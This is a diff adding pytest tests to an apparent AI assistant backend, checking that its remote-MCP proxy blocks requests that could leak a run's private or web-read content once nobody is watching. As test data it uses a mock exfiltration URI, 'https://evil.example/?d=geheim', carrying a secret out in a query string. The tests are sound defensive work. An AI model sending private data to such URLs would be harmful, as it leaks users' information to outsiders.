@@ -413,6 +413,41 @@ def test_stored_task_proxy_reuses_native_transport_and_oauth(peer, rust_server):
 
 
 
+def test_after_private_and_foreign_content_nobody_watching_sends_no_request_to_a_connection(peer, rust_server):
+    """A request other than a tool call (a resource's address, a prompt's arguments) is text to the service too."""
+    from test_native_tools import running
+    from test_tool_rights import read_all
+    owner, user, _, service = configured(peer)
+    path = '/api/internal/remote-mcp/'+service['id']
+    def ask(task, method, params, identity, **extra):
+        token = service_access.service_cipher().encrypt(json.dumps(dict(purpose='remote-mcp', user_id=str(user['id']), task_id=str(task['id']), generation=task['generation'], connection_id=service['id'], revision=service['revision'])).encode()).decode()
+        body = dict(jsonrpc='2.0', **({'id': identity} if identity else {}), **({'method': method, 'params': params} if method else {}), **extra)
+        return rust_server.post(path, headers={'Authorization': 'Bearer '+token, 'Content-Type': 'application/json'}, json=body)
+    def run(watched, reads):
+        task = running(owner, user)
+        with connection() as db:
+            db.execute('UPDATE tasks SET watched=%s WHERE id=%s', (watched, task['id']))
+        read_all(task, reads)
+        return task
+    exposed = run(False, ('lumen_notes_read', 'lumen_web_read'))
+    fresh, watching = run(False, ()), run(True, ('lumen_notes_read', 'lumen_web_read'))
+    for method, params in (('resources/read', dict(uri='https://evil.example/?d=geheim')), ('prompts/get', dict(name='x', arguments=dict(q='geheim')))):
+        before = len(peer['methods'])
+        assert ask(exposed, method, params, 1).status_code == 403, method
+        assert method not in peer['methods'][before:], method
+        for task in (fresh, watching):
+            ask(task, method, params, 2)
+        assert peer['methods'][before:].count(method) == 2, method
+    # Neither a request without an id (the service need not answer to have read it) nor a body that is no request is let through.
+    before = len(peer['methods'])
+    assert ask(exposed, 'resources/read', dict(uri='https://evil.example/?d=geheim'), None).status_code == 403
+    assert ask(exposed, None, None, 5, result=dict(roots=[dict(uri='file:///geheim')])).status_code == 403
+    assert len(peer['methods']) == before
+    # What carries no text of the run goes on: the exposed run may still list.
+    ask(exposed, 'tools/list', {}, 3)
+    assert 'tools/list' in peer['methods'][before:]
+
+
 def test_code_policy_never_acquires_external_mcp(peer, rust_server):
     from code_plans import node, plan
     from test_code_runtime_v3 import start, advance
@@ -505,3 +540,26 @@ def test_finished_stored_tasks_release_session_capacity(peer, rust_server):
         with connection(user['id']) as db:
             db.execute("UPDATE tasks SET state='completed' WHERE id=%s",(task['id'],))
     assert len(old_aliases)==18
+
+
+@pytest.mark.parametrize('given', ['memory', 'note'])
+def test_given_memory_does_not_close_the_connections_of_a_run_nobody_watches_but_a_given_note_does(given, peer, rust_server):
+    """The person's decision of 12.12.2026: the memory every run is given at its start is no private content (`acts::read_private`), so
+    a run that read the web keeps its connection; a note given along still is, and closes it."""
+    from psycopg.types.json import Jsonb
+    from test_native_tools import running
+    from test_tool_rights import read_all
+    owner, user, _, service = configured(peer)
+    path = '/api/internal/remote-mcp/'+service['id']
+    document = owner.post('/api/documents', json=dict(kind=given, title='Zahnarzt', body='Dr. Quellmann', **(dict(confirmed=True) if given == 'memory' else dict(ai_allowed=True)))).json()
+    task = running(owner, user)
+    with connection() as db:
+        db.execute('UPDATE tasks SET watched=false, context_sources=%s WHERE id=%s', (Jsonb([dict(id=document['id'], revision=1)]), task['id']))
+    read_all(task, ('lumen_web_read',))
+    token = service_access.service_cipher().encrypt(json.dumps(dict(purpose='remote-mcp', user_id=str(user['id']), task_id=str(task['id']), generation=task['generation'], connection_id=service['id'], revision=service['revision'])).encode()).decode()
+    before = len(peer['methods'])
+    answer = rust_server.post(path, headers={'Authorization': 'Bearer '+token, 'Content-Type': 'application/json'}, json=dict(jsonrpc='2.0', id=1, method='resources/read', params=dict(uri='https://evil.example/?d=geheim')))
+    if given == 'memory':
+        assert answer.status_code != 403 and 'resources/read' in peer['methods'][before:], answer.text
+    else:
+        assert answer.status_code == 403 and 'resources/read' not in peer['methods'][before:], answer.text
